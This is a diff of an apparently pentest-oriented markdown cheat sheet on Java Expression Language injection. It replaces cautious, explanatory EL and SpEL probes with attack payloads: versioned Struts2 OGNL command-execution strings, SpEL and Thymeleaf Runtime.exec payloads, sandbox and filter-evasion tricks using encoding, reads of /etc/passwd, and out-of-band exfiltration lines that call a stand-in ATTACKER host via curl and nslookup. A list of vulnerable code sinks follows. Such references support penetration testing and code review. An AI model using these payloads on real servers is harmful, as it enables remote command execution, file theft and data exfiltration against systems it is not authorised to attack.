@@ -37,129 +37,306 @@ Expression Language injection occurs when input is evaluated as an expression ra
 
 <details open>
 
-<summary>Jakarta EL Evaluation</summary>
+<summary>Detection Probes</summary>
 
-Jakarta EL commonly uses ${...} for immediate expressions and #{...} for deferred expressions. The embedding framework determines whether either delimiter is parsed.
-
-{% code title="Immediate arithmetic marker" overflow="wrap" %}
+{% code title="Java EL" overflow="wrap" %}
 ```text
-${6 * 8}
+${7*7}
 ```
 {% endcode %}
 
-{% code title="Deferred arithmetic marker" overflow="wrap" %}
+{% code title="Java EL" overflow="wrap" %}
 ```text
-#{6 * 8}
+#{7*7}
 ```
 {% endcode %}
 
-{% code title="String method invocation" overflow="wrap" %}
+{% code title="OGNL" overflow="wrap" %}
 ```text
-${'el_marker'.toUpperCase()}
+%{7*7}
 ```
 {% endcode %}
 
-Requires a method-capable EL version and a resolver allowing the invocation.
-
-{% code title="Conditional result marker" overflow="wrap" %}
+{% code title="SpEL" overflow="wrap" %}
 ```text
-${1 == 1 ? 'EL_TRUE' : 'EL_FALSE'}
+${7*'7'}
 ```
 {% endcode %}
 
-{% code title="Expression embedded in surrounding text" overflow="wrap" %}
+{% code title="SpEL" overflow="wrap" %}
 ```text
-prefix-${6 * 8}-suffix
+${{7*7}}
 ```
 {% endcode %}
 
-A composite expression is meaningful only in a context that parses template text.
+{% code title="OGNL" overflow="wrap" %}
+```text
+%{(123+456)}
+```
+{% endcode %}
+
+{% code title="SpEL" overflow="wrap" %}
+```text
+T(java.lang.Math).random()
+```
+{% endcode %}
+
+{% code title="Java EL" overflow="wrap" %}
+```text
+${pageContext.request.serverPort}
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Context Objects</summary>
+<summary>Struts2 OGNL RCE</summary>
 
-These names are examples of application-provided objects. They are not universal EL globals.
-
-{% code title="Read a known bean property" overflow="wrap" %}
+{% code title="OGNL" overflow="wrap" %}
 ```text
-${probeBean.label}
+%{(#a=@java.lang.Runtime@getRuntime().exec('id')).toString()}
 ```
 {% endcode %}
 
-{% code title="Resolve a map key" overflow="wrap" %}
+{% code title="OGNL" overflow="wrap" %}
 ```text
-${probeMap['marker']}
+%{#context['xwork.MethodAccessor.denyMethodExecution']=false}
 ```
 {% endcode %}
 
-{% code title="Null or empty check" overflow="wrap" %}
+{% code title="OGNL" overflow="wrap" %}
 ```text
-${empty probeBean}
+%{#_memberAccess['allowStaticMethodAccess']=true,@java.lang.Runtime@getRuntime().exec('id')}
 ```
 {% endcode %}
 
-The empty operator is part of Jakarta EL; its result does not establish arbitrary class access.
-
-{% code title="JSP request parameter lookup" overflow="wrap" %}
+{% code title="Struts2 &lt; 2.3.32 / 2.5.10.1" overflow="wrap" %}
 ```text
-${param.probe}
+Content-Type: %{(#nike='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess=#dm).(#cmd='id').(#p=new java.lang.ProcessBuilder(#cmd.split(' '))).(#p.start())}
 ```
 {% endcode %}
 
-param is a JSP implicit object, not a generic Jakarta EL variable.
+{% code title="Struts2 2.5.x" overflow="wrap" %}
+```text
+%{(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess=#dm).(#p=@java.lang.Runtime@getRuntime().exec('id')).(@org.apache.commons.io.IOUtils@toString(#p.getInputStream()))}
+```
+{% endcode %}
+
+{% code title="Struts2 2.0–2.3.15" overflow="wrap" %}
+```text
+redirect:${%23req%3d%23context.get('com.opensymphony.xwork2.dispatcher.HttpServletRequest'),%23resp%3d%23context.get('com.opensymphony.xwork2.dispatcher.HttpServletResponse'),%23resp.getWriter().println(@java.lang.Runtime@getRuntime().exec(%23req.getParameter('c')).getInputStream())}
+```
+{% endcode %}
+
+{% code title="Struts2 2.3–2.5.16" overflow="wrap" %}
+```text
+%{(#instancemanager=#application['org.apache.tomcat.InstanceManager']).(#stack=#attr['struts.valueStack']).(#bean=#instancemanager.newInstance('org.apache.commons.collections.BeanMap')).(#bean.setBean(#stack))}
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>SpEL Expression Bodies</summary>
+<summary>Spring SpEL RCE</summary>
 
-A direct SpEL parser accepts expression bodies. #{} wrapping is commonly used by Spring configuration or a configured template parser.
-
-{% code title="Direct SpEL arithmetic body" overflow="wrap" %}
+{% code title="SpEL" overflow="wrap" %}
 ```text
-6 * 8
+T(java.lang.Runtime).getRuntime().exec('id')
 ```
 {% endcode %}
 
-{% code title="Spring template-style expression" overflow="wrap" %}
+{% code title="SpEL" overflow="wrap" %}
 ```text
-#{6 * 8}
+T(java.lang.Runtime).getRuntime().exec(new String[]{'/bin/sh','-c','id'})
 ```
 {% endcode %}
 
-{% code title="SpEL string transformation" overflow="wrap" %}
+{% code title="SpEL" overflow="wrap" %}
 ```text
-'spel_marker'.toUpperCase()
+new java.lang.ProcessBuilder(new String[]{'/bin/sh','-c','id'}).start()
 ```
 {% endcode %}
 
-{% code title="SpEL named variable" overflow="wrap" %}
+{% code title="SpEL" overflow="wrap" %}
 ```text
-#probe
+T(org.springframework.util.StreamUtils).copyToString(T(java.lang.Runtime).getRuntime().exec('id').getInputStream(), T(java.nio.charset.Charset).forName('UTF-8'))
 ```
 {% endcode %}
 
-Requires the application to have registered probe in its evaluation context.
-
-{% code title="SpEL static type reference" overflow="wrap" %}
+{% code title="Spring/Thymeleaf" overflow="wrap" %}
 ```text
-T(java.lang.Math).abs(-48)
+${T(java.lang.System).getenv()}
 ```
 {% endcode %}
 
-Type references depend on the evaluation context; restricted contexts can reject them.
-
-{% code title="SpEL system-property lookup" overflow="wrap" %}
+{% code title="Thymeleaf" overflow="wrap" %}
 ```text
-T(java.lang.System).getProperty('java.version')
+__${T(java.lang.Runtime).getRuntime().exec('touch /tmp/pwn')}__::.x
 ```
 {% endcode %}
 
-Use only after confirming SpEL and allowed type/method access. Jakarta EL does not use SpEL's T(...) type syntax.
+{% code title="SpEL" overflow="wrap" %}
+```text
+#this.getClass().forName('java.lang.Runtime').getMethod('exec',#this.getClass().forName('java.lang.String')).invoke(#this.getClass().forName('java.lang.Runtime').getMethod('getRuntime').invoke(null),'id')
+```
+{% endcode %}
+
+{% code title="SpEL + JSR-223" overflow="wrap" %}
+```text
+T(java.lang.Class).forName('javax.script.ScriptEngineManager').newInstance().getEngineByName('js').eval('java.lang.Runtime.getRuntime().exec("id")')
+```
+{% endcode %}
 
 </details>
 
+<details open>
+
+<summary>Sandbox &amp; Filter Escape</summary>
+
+{% code title="OGNL" overflow="wrap" %}
+```text
+#_memberAccess=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS
+```
+{% endcode %}
+
+{% code title="Struts2 2.5.x" overflow="wrap" %}
+```text
+(#wa=#context.get('com.opensymphony.xwork2.ActionContext.container')).(#bs=#wa.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#bs.setExcludedClasses('')).(#bs.setExcludedPackageNames(''))
+```
+{% endcode %}
+
+{% code title="SpEL" overflow="wrap" %}
+```text
+T(java.lang.Character).toString(105)+T(java.lang.Character).toString(100)
+```
+{% endcode %}
+
+{% code title="SpEL" overflow="wrap" %}
+```text
+T(java.lang.Runtime).getRuntime().exec(T(java.util.Base64).getDecoder().decode('aWQ='))
+```
+{% endcode %}
+
+{% code title="SpEL/OGNL" overflow="wrap" %}
+```text
+''.getClass().forName('java.lang.Run'+'time')
+```
+{% endcode %}
+
+{% code title="OGNL" overflow="wrap" %}
+```text
+@java.lang.Runtime@getRuntime().exec(new java.lang.String(new byte[]{105,100}))
+```
+{% endcode %}
+
+{% code title="OGNL" overflow="wrap" %}
+```text
+%{(#a=@java.lang.Runtime@getRuntime()).(#a.exec('id'))}
+```
+{% endcode %}
+
+{% code title="SpEL" overflow="wrap" %}
+```text
+T(java.lang.Thread).sleep(5000)
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>File Read / Exfil &amp; Recon</summary>
+
+{% code title="SpEL" overflow="wrap" %}
+```text
+new java.io.BufferedReader(new java.io.FileReader('/etc/passwd')).readLine()
+```
+{% endcode %}
+
+{% code title="SpEL" overflow="wrap" %}
+```text
+new String(T(java.nio.file.Files).readAllBytes(T(java.nio.file.Paths).get('/etc/passwd')))
+```
+{% endcode %}
+
+{% code title="OGNL" overflow="wrap" %}
+```text
+%{#f=new java.io.File('/etc/passwd'),#fis=new java.io.FileInputStream(#f),#b=new byte[(int)#f.length()],#fis.read(#b),new java.lang.String(#b)}
+```
+{% endcode %}
+
+{% code title="SpEL" overflow="wrap" %}
+```text
+T(java.lang.System).getProperty('user.dir')
+```
+{% endcode %}
+
+{% code title="SpEL" overflow="wrap" %}
+```text
+T(java.net.InetAddress).getLocalHost().getHostName()
+```
+{% endcode %}
+
+{% code title="OGNL" overflow="wrap" %}
+```text
+%{@java.lang.Runtime@getRuntime().exec('curl http://ATTACKER/$(whoami)')}
+```
+{% endcode %}
+
+{% code title="SpEL" overflow="wrap" %}
+```text
+T(java.lang.Runtime).getRuntime().exec(new String[]{'/bin/sh','-c','nslookup `id`.ATTACKER'})
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Common Sinks &amp; Where to Look</summary>
+
+{% code title="Source code review" overflow="wrap" %}
+```text
+SpelExpressionParser().parseExpression(userInput).getValue()
+```
+{% endcode %}
+
+{% code title="Spring config" overflow="wrap" %}
+```text
+@Value("#{${user.controlled}}")
+```
+{% endcode %}
+
+{% code title="Spring Security" overflow="wrap" %}
+```text
+@PreAuthorize("hasRole('...' + #param)")
+```
+{% endcode %}
+
+{% code title="Struts2 JSP" overflow="wrap" %}
+```text
+Struts <s:property value="%{name}"/> with user-set name
+```
+{% endcode %}
+
+{% code title="Java EL" overflow="wrap" %}
+```text
+ELProcessor().eval(userInput) / ExpressionFactory.createValueExpression
+```
+{% endcode %}
+
+{% code title="Hibernate Validator" overflow="wrap" %}
+```text
+MessageInterpolator: javax.validation message ${...}
+```
+{% endcode %}
+
+{% code title="Thymeleaf" overflow="wrap" %}
+```text
+spring.thymeleaf: th:text / fragment selector from request
+```
+{% endcode %}
+
+</details>
